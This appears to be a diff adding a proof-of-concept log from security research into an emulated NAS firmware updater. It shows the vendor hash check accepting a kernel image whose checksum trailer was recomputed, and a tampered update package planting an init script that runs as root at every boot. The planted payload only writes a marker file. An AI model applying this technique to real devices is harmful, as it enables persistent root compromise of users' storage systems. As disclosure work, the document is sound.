@@ -1,0 +1,155 @@
+### 0. Emulated device before the attack
+uname -a: Linux TNAS 6.1.0-50-arm64 #1 SMP Debian 6.1.176-1 (2026-07-02) aarch64 GNU/Linux
+PID 1: procd, TOS version: TOS3_A1.0_4.2.44, web UI: <title>TOS Loading
+tcp        0      0 0.0.0.0:6379            0.0.0.0:*               LISTEN      
+tcp        0      0 0.0.0.0:5443            0.0.0.0:*               LISTEN      
+tcp        0      0 0.0.0.0:8181            0.0.0.0:*               LISTEN      
+tcp        0      0 :::6379                 :::*                    LISTEN      
+tcp        0      0 :::5050                 :::*                    LISTEN      
+
+### 1. Vendor flash-image check (lib/upgrade/platform.sh, unmodified)
+[v] verifying checksum on /tmp/firmware.img, offset: 0, size:15466528
+platform_hash_verification /tmp/firmware.img 0 15466528   # genuine package image (tmp/firmware_1g.img) -> rc=0
+[v] verifying checksum on /tmp/firmware.img, offset: 0, size:15466528
+platform_hash_verification /tmp/firmware.img 0 15466528   # kernel patched, SHA-256 trailer recomputed by the PoC -> rc=0
+
+### 2. platform_check_image / platform_do_upgrade = what /bin/up.sh -> sysupgrade -k 1 runs
+real /proc/mtd: absent (emulation kernel has no MTD) -> stand-ins in /lab/mtdstub: 'cat /proc/mtd' = F2-210 partition table, 'mtd write' = capture
+cat  mtd
+[v] platform_check_image
+[v] image path/url: /lab/img/fw_tampered.img
+[v] verifying checksum on /tmp/firmware.img, offset: 0, size:15466528
+Invalid image. Contents do not match checksum (image:77fbdc056964b93ba2cd34d2fbb9bae42ac7392f8751d892d39cc663df04394f calculated:363061322ab6e962f61469b8e5919d1259d43ff4e97d7893968ca1787ea68b2f)
+platform_check_image(patched image, stale trailer) -> rc=1
+[v] platform_check_image
+[v] image path/url: /lab/img/fw_tampered_rehash.img
+[v] verifying checksum on /tmp/firmware.img, offset: 0, size:15466528
+platform_check_image(attacker image) -> rc=0
+staged /tmp/firmware.img: 15466528 bytes, bytes at offset 1867776: B15-02POC
+[v] platform_do_upgrade start
+[v] image path/url: /tmp/firmware.img
+[v] verifying checksum on /tmp/firmware.img, offset: 0, size:327680
+[v] verifying checksum on /tmp/firmware.img, offset: 327680, size:1441792
+[v] verifying checksum on /tmp/firmware.img, offset: 1769472, size:65536
+[v] verifying checksum on /tmp/firmware.img, offset: 1835008, size:7864320
+[v] verifying checksum on /tmp/firmware.img, offset: 9699328, size:5767168
+[v] platform_do_upgrade end
+platform_do_upgrade(attacker image) -> rc=0
+bytes the vendor code passed to 'mtd write':
+mtd write - logo : 327680 bytes, sha256 023861758b0a5750748095f21e2c17e89566a52d06fbc6cca8be32704263749e
+mtd write - afw : 1441792 bytes, sha256 a8d619ea2b141115a7c5c71f39f4e6e20dc0329cb8e4774ee7d306c43caae865
+mtd write - dtb : 65536 bytes, sha256 25f30e0555269705caa3c326bb615060678be428fdc4228000f7b5ec6f26f2ff
+mtd write - kernel : 7864320 bytes, sha256 facfe70d1bb5255c20d671c632129d2a2bfe311031d88f5a93417a213efc9453
+mtd write - initrd : 5767168 bytes, sha256 0ee31423e48a0b2634577df633807bf7e71c5bcf4f24584b89ebf19492c26adb
+kernel partition handed to 'mtd write - kernel' DIFFERS from the genuine one: B15-02POC at partition offset 32768
+
+### 3. Vendor installer (genuine /etc/base/update/install from the package) on a tampered package
+package in /etc/base/update = genuine control files (install, version, low_version, ...) + attacker files:
+-rwxr-xr-x 1 root root      279 Jan  1  1970 /etc/base/update/etc/init.d/S99b1502poc
+-rwxr-xr-x 1 root root      279 Jan  1  1970 /etc/base/update/etc/rc.d/S99b1502poc
+-rw-r--r-- 1 root root 15466528 Jan  1  1970 /etc/base/update/tmp/firmware_1g.img
+80c6f5288ad994aa973f369d99e8c6295fb2520b1eb666478c0363e86b702edd  /etc/base/update/etc/init.d/S99b1502poc
+6c40deea08333265598053ddf85ce0f8bf93a46f44b36a761701ea48e34f7425  /etc/base/update/tmp/firmware_1g.img
+672c55accdbc942e16982e6c69ba49fa10b68e637e474f4058c55ac4c03d28c4  /etc/base/update/install
+before: /etc/init.d/S99b1502poc does not exist
+installed version TOS3_A1.0_4.2.44 / package version TOS3_A1.0_4.2.44
+--- running install (PATH=/lab/bin:$PATH: stand-ins for uname [vendor kernel id] and reboot [keep the VM up])
+{"update":{"now":0,"total":17,"complete":0,"reboot":1,"title":"Caution","error":"","step":"","description":""}} 
+service upnpd stop
+service ftp stop
+service httpd stop
+service iscsid stop
+service netatalk stop
+service nfs stop
+service online stop
+service samba stop
+service telnet_service stop
+service ssh_service stop
+service cron stop
+kill regcloud 
+kill minidlnad 
+kill role 
+kill ddns-phddns 
+kill nasips 
+kill upnpportmap 
+kill smbftpd 
+kill smbd 
+{"update":{"now":0,"total":17,"complete":0,"reboot":1,"title":"Caution","error":"","step":"clean base space","description":""}} 
+clean /etc/sc.d/sshd 
+clean /etc/init.d/sshd 
+clean /etc.default/sc.d/sshd 
+clean /etc.default/init.d/sshd 
+clean /etc/sc.d/telnetd 
+clean /etc/init.d/telnetd 
+clean /etc.default/sc.d/telnetd 
+clean /etc.default/init.d/telnetd 
+clean /etc/nginx/conf.d/vodafone.conf 
+clean /etc.default/nginx/conf.d/vodafone.conf 
+clean /etc/base/dlna_cache 
+clean /etc/base/syslog.db 
+clean /etc/base/syslog.db.dat 
+clean /etc/rc.d/S99msgcenter 
+clean /etc.default/rc.d/S99msgcenter 
+clean /etc.default/base/dlna_cache 
+clean /etc.default/base/syslog.db.dat 
+clean /usr/bin/wget 
+clean /usr/www/mod/1.Control/2.NetManage/4.server.php 
+clean /usr/www/mod/1.Control/3.Storage/1.disk.php 
+clean /usr/www/mod/1.Control/3.Storage/2.raid.php 
+clean /usr/www/mod/1.Control/3.Storage/3.iscsi.php 
+clean /usr/www/mod/1.Control/3.Storage/4.iscsi.php 
+clean /usr/www/mod/1.Control/3.Storage/4.virtual.php 
+clean /usr/www/mod/1.Control/3.Storage/5.dev.php 
+clean /usr/www/mod/1.Control/3.Storage/6.hotspare.php 
+clean /usr/www/mod/3.Backup/1.RsyncServer.php 
+clean /usr/www/mod/3.Backup/4.bakTodev.php 
+clean /usr/www/mod/3.Backup/5.baklocal.php 
+clean /usr/www/m1.php 
+clean /usr/www/m2.php 
+clean /usr/bin/curl 
+clean /.eraseAcl 
+[OK] update /etc/base/update/bin/up.sh -> /bin/up.sh
+{"update":{"now":1,"total":17,"complete":0,"reboot":1,"title":"Caution","error":"","step":"update sys app","description":""}} 
+[OK]: safe copy /etc/init.d/TOSUP-S99b1502poc-20261228171243 to /etc/init.d/S99b1502poc
+[OK] update /etc/base/update/etc/init.d/S99b1502poc -> /etc/init.d/S99b1502poc
+{"update":{"now":2,"total":17,"complete":0,"reboot":1,"title":"Caution","error":"","step":"update sys app","description":""}} 
+[OK]: safe copy /etc/rc.d/TOSUP-S99b1502poc-20261228171243 to /etc/rc.d/S99b1502poc
+[OK] update /etc/base/update/etc/rc.d/S99b1502poc -> /etc/rc.d/S99b1502poc
+{"update":{"now":3,"total":17,"complete":0,"reboot":1,"title":"Caution","error":"","step":"update sys app","description":""}} 
+[OK] update /etc/base/update/lib/upgrade/platform.sh -> /lib/upgrade/platform.sh
+{"update":{"now":4,"total":17,"complete":0,"reboot":1,"title":"Caution","error":"","step":"update sys app","description":""}} 
+[OK] update /etc/base/update/root/.kernel -> /root/.kernel
+{"update":{"now":5,"total":17,"complete":0,"reboot":1,"title":"Caution","error":"","step":"update sys app","description":""}} 
+[OK] update /etc/base/update/sbin/sysupgrade -> /sbin/sysupgrade
+{"update":{"now":6,"total":17,"complete":0,"reboot":1,"title":"Caution","error":"","step":"update sys app","description":""}} 
+[OK]: safe copy /tmp/TOSUP-firmware_1g.img-20261228171244 to /tmp/firmware_1g.img
+[OK] update /etc/base/update/tmp/firmware_1g.img -> /tmp/firmware_1g.img
+{"update":{"now":7,"total":17,"complete":0,"reboot":1,"title":"Caution","error":"","step":"update sys app","description":""}} 
+[OK] update /etc/base/update/usr/www/version -> /usr/www/version
+{"update":{"now":8,"total":17,"complete":0,"reboot":1,"title":"Caution","error":"","step":"update sys app","description":""}} 
+{"update":{"now":17,"total":17,"complete":1,"reboot":1,"title":"Caution","error":"","step":"all done","description":""}} 
+install complete!!!
+install exit code: 0
+
+### 4. Device state after the update
+-rwxr-xr-x 1 root root 279 Dec 28 17:12 /etc/init.d/S99b1502poc
+-rwxr-xr-x 1 root root 279 Dec 28 17:12 /etc/rc.d/S99b1502poc
+#!/bin/sh /etc/rc.common
+# Planted by the B15-02 proof-of-concept. This file is NOT part of the vendor image.
+# It is a normal OpenWrt/TOS init script: procd runs it as root at every boot.
+START=99
+start() {
+	echo "B15-02 PoC: attacker code ran as root" > /tmp/b1502_pwned.txt
+}
+80c6f5288ad994aa973f369d99e8c6295fb2520b1eb666478c0363e86b702edd  /etc/init.d/S99b1502poc
+6c40deea08333265598053ddf85ce0f8bf93a46f44b36a761701ea48e34f7425  /tmp/firmware_1g.img
+6c40deea08333265598053ddf85ce0f8bf93a46f44b36a761701ea48e34f7425  /lab/pkg/tmp/firmware_1g.img
+rc.common /etc/init.d/S99b1502poc start -> rc=0
+B15-02 PoC: attacker code ran as root
+staged image vs vendor pre-flash check:
+[v] platform_check_image
+[v] image path/url: /tmp/firmware_1g.img
+[v] verifying checksum on /tmp/firmware.img, offset: 0, size:15466528
+platform_check_image(staged /tmp/firmware_1g.img) -> rc=0
+-rw-r--r-- 1 root root 0 Dec 28 17:12 /tmp/update.restart
+=== B15-02 PoC end ===
